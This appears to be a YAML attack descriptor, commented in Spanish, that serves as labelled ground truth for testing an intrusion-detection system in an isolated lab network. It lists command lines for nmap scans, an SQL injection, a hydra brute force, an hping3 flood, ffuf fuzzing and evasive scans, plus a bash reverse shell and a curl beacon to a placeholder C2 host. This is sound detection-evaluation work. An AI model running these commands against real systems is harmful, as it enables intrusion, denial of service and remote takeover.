@@ -1,0 +1,141 @@
+# Descriptor de ataques (contrato C1 - ground truth)
+# Cada entrada: categoría, herramienta, parámetros, marcador de inicio/fin, expected_detectable.
+# expected_detectable ∈ {yes, partial, no} — declarado por diseño, no por resultado.
+
+attacks:
+  - id: TA-01
+    category: Reconnaissance
+    tool: nmap
+    variants:
+      - name: tcp_connect
+        command: nmap -sT -p- --open <dst>
+        expected_detectable: yes
+        duration_s: 30
+      - name: syn_scan
+        command: nmap -sS -p- --open <dst>
+        expected_detectable: yes
+        duration_s: 30
+      - name: udp_scan
+        command: nmap -sU --top-ports 100 <dst>
+        expected_detectable: partial
+        duration_s: 60
+
+  - id: TA-02
+    category: Exploits
+    tool: metasploit/curl
+    variants:
+      - name: web_sqli
+        command: curl '<dst>/login?user=admin\'--'
+        expected_detectable: yes
+        duration_s: 5
+      - name: mail_bruteforce
+        command: hydra -L users -P passwds smtp://<dst>
+        expected_detectable: yes
+        duration_s: 60
+
+  - id: TA-03
+    category: DoS
+    tool: slowloris/hping3
+    variants:
+      - name: slowloris_http
+        command: slowloris <dst>
+        expected_detectable: yes
+        duration_s: 60
+      - name: http_flood
+        command: hping3 -S -p 80 --flood <dst>
+        expected_detectable: yes
+        duration_s: 30
+        scoped: true  # acotado, no afecta a otros usuarios
+
+  - id: TA-04
+    category: Backdoors
+    tool: reverse_shell/beacon
+    variants:
+      - name: reverse_shell_sim
+        command: bash -i >& /dev/tcp/<c2>/4444 0>&1
+        expected_detectable: yes
+        duration_s: 10
+      - name: c2_beacon
+        command: curl --retry 5 --retry-delay 5 <c2>/beacon
+        expected_detectable: yes
+        duration_s: 30
+
+  - id: TA-05
+    category: Fuzzers
+    tool: ffuf/custom
+    variants:
+      - name: http_fuzz_custom
+        command: ffuf -u '<dst>/FUZZ' -w wordlist.txt
+        expected_detectable: yes
+        duration_s: 60
+      - name: https_fuzz_custom
+        command: ffuf -u 'https://<dst>/FUZZ' -w wordlist.txt
+        expected_detectable: partial
+        duration_s: 60
+
+  - id: TA-06
+    category: Analysis
+    tool: nikto
+    variants:
+      - name: vuln_scan
+        command: nikto -h <dst>
+        expected_detectable: yes
+        duration_s: 60
+
+  - id: TA-07
+    category: Generic
+    tool: patrón_documentado
+    variants:
+      - name: generic_pattern
+        command: patrón genérico de aproximación
+        expected_detectable: partial
+        duration_s: 30
+
+  - id: TA-08
+    category: Shellcode
+    tool: metasploit
+    variants:
+      - name: metasploit_payload
+        command: payload estándar en entorno aislado
+        expected_detectable: yes
+        duration_s: 10
+
+  - id: TA-09
+    category: Evasivas
+    tool: nmap/ffuf/custom
+    variants:
+      - name: slow_scan
+        command: nmap -T2 --scan-delay 5s <dst>
+        expected_detectable: partial
+        duration_s: 300
+      - name: fragmentation
+        command: nmap -f <dst>
+        expected_detectable: partial
+        duration_s: 60
+      - name: https_encrypted
+        command: ffuf -u 'https://<dst>/FUZZ' -w wordlist.txt
+        expected_detectable: no
+        duration_s: 60
+      - name: payload_change
+        command: carga personalizada sin firma conocida
+        expected_detectable: no
+        duration_s: 60
+
+  - id: TA-10
+    category: Worms
+    tool: none
+    variants:
+      - name: worm_not_reproducible
+        command: no reproducible fielmente
+        expected_detectable: no
+        duration_s: 0
+        excluded: true  # plan v5 §10: documentar exclusión
+
+reglas:
+  - ground_truth_dir: attacks/groundtruth/<exp_id>/run-NN.csv
+  - schema: run, attack_run_id, category, attack_name, tool, ts_start_utc, ts_end_utc, src_ip, dst_ip, dst_port, service, params_hash, expected_detectable, notes
+  - cada_corrida_genera_entrada_con_timestamps_alta_resolucion: true
+  - ataques_https_para_experimento: B3
+  - expected_detectable_pre_declarado: true
+  - aislacion: redes RFC1918, sin salida a Internet
+
